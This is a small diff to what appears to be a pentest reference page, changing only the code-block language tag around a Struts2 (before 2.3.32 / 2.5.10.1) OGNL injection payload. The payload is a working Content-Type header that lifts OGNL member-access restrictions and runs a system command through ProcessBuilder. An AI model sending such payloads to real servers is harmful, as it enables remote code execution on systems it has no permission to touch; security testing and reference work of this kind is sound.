@@ -112,7 +112,7 @@ ${pageContext.request.serverPort}
 {% endcode %}
 
 {% code title="Struts2 &lt; 2.3.32 / 2.5.10.1" overflow="wrap" %}
-```text
+```http
 Content-Type: %{(#nike='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess=#dm).(#cmd='id').(#p=new java.lang.ProcessBuilder(#cmd.split(' '))).(#p.start())}
 ```
 {% endcode %}
